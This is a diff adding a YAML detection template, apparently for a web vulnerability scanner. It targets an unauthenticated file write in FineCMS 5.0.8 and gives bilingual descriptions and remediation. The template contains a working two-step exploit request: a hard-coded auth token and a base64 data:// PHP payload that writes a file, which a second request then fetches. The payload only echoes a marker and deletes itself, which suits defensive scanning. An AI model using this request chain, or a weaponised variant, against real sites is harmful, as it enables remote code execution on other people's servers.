@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-finecms-data2-upload
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /index.php?c=api&m=data2&auth=50ce0d2401ce4802751739552c8e4467&param=update_avatar&file=data:image/php;base64,PD9waHAgZWNobyAidHM3ZjNhOWMyZThiMWQ0cDYiO0B1bmxpbmsoX19GSUxFX18pOz8+
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 固定 auth 凭据调用 data2/update_avatar，file 参数 data:// 协议写入自删除 PHP
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /uploadfile/member/0/0x0.php
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 回取写入文件，验证标记回显（文件已被 unlink 清理）
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: FineCMS
+Lang:
+  - php
+Tags:
+  - upload
+  - rce
+  - unauth
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: FineCMS 5.0.8 data2 update_avatar 未授权任意文件写入（取回验证）
+    Description: |
+      FineCMS v5.0.8 的 /index.php?c=api&m=data2 使用硬编码 auth 凭据
+      （50ce0d2401ce4802751739552c8e4467）即可未授权调用 update_avatar，
+      file 参数接受 data:// 伪协议，内容被 base64 解码后写入
+      /uploadfile/member/0/0x0.php。
+      判定依据（**两步取回验证**）：第 2 步 GET /uploadfile/member/0/0x0.php，
+      只有响应包含探测标记 ts7f3a9c2e8b1d4p6（PHP 真被执行）才判定漏洞。
+      已知边界：写入的 PHP echo 标记后立即 unlink 自删除，不在目标留可利用文件；
+      落盘路径/文件名因版本略有差异时可能漏报（非误报）。
+    Solution: |
+      更换/移除硬编码 auth 凭据；file 参数禁止 data:// 伪协议；落盘目录禁 PHP 解析。
+  en:
+    Name: FineCMS 5.0.8 data2 update_avatar Unauthenticated Arbitrary File Write (Fetch-back)
+    Description: |
+      FineCMS v5.0.8 /index.php?c=api&m=data2 accepts a hard-coded auth token
+      (50ce0d2401ce4802751739552c8e4467) for unauthenticated update_avatar calls; the file
+      parameter accepts the data:// pseudo-protocol whose base64 payload is decoded and
+      written to /uploadfile/member/0/0x0.php.
+      Detection (two-step fetch-back): step 2 GETs /uploadfile/member/0/0x0.php; a hit
+      requires the response to contain the probe marker ts7f3a9c2e8b1d4p6 (proving PHP
+      executed).
+      Known limits: the written PHP unlinks itself after echoing the marker, leaving no
+      exploitable file; path/filename differences across versions may miss (false negative).
+    Solution: |
+      Rotate/remove the hard-coded auth token; block data:// in the file parameter; disable
+      PHP parsing in upload dirs.
